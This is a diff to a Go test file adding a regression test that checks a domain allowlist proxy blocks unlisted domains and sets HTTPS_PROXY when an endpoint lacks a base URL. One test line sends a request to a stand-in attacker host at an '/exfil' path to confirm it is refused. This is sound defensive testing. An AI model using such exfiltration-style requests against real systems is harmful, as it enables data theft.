@@ -6,6 +6,7 @@ import (
 	"net"
 	"net/http"
 	"net/http/httptest"
+	"net/url"
 	"os"
 	"os/exec"
 	"path/filepath"
@@ -243,5 +244,44 @@ func TestOpenZoneConsultRejectsRepoWorkdirFailClosed(t *testing.T) {
 	})
 	if err != nil {
 		t.Fatalf("expected clean non-repo scratch dir to succeed in open Consult, got err=%v (out=%+v)", err, out)
+	}
+}
+
+func TestOpenAllowedDomainsWithEmptyBaseURLEnforcesAllowlistProxy(t *testing.T) {
+	// P1 regression: declaring allowed_domains WITHOUT base_url (relying on CLI's built-in endpoint)
+	// MUST still start StartOpenDomainAllowlistProxy and inject HTTP_PROXY/HTTPS_PROXY!
+	ep := zone.EndpointProfile{
+		Name:           "cli-default-open",
+		Zone:           zone.Open,
+		BaseURL:        "",
+		AllowedDomains: []string{"docs.vendor.example"},
+	}
+	proxy, err := delegate.StartOpenDomainAllowlistProxy(ep)
+	if err != nil {
+		t.Fatalf("expected StartOpenDomainAllowlistProxy to succeed with empty BaseURL, got %v", err)
+	}
+	defer proxy.Close()
+
+	// Forward request to an unlisted domain MUST be blocked with 403 Forbidden!
+	proxyURL, _ := url.Parse(proxy.LocalTCPURL)
+	client := &http.Client{Transport: &http.Transport{Proxy: http.ProxyURL(proxyURL)}}
+	resp, err := client.Get("http://unapproved.attacker.example/exfil")
+	if err != nil {
+		t.Fatalf("proxy GET failed unexpectedly: %v", err)
+	}
+	defer resp.Body.Close()
+	if resp.StatusCode != http.StatusForbidden {
+		t.Fatalf("expected 403 Forbidden for unlisted domain via empty-base_url open proxy, got %d", resp.StatusCode)
+	}
+
+	env := delegate.BuildSanitizedEnv([]string{"PATH=/usr/bin"}, "/tmp/h", "/tmp/t", zone.Open, ep, proxy.LocalTCPURL, "", nil)
+	hasHTTPSProxy := false
+	for _, kv := range env {
+		if kv == "HTTPS_PROXY="+proxy.LocalTCPURL {
+			hasHTTPSProxy = true
+		}
+	}
+	if !hasHTTPSProxy {
+		t.Fatalf("expected HTTPS_PROXY=%s in BuildSanitizedEnv for open AllowedDomains, got %v", proxy.LocalTCPURL, env)
 	}
 }
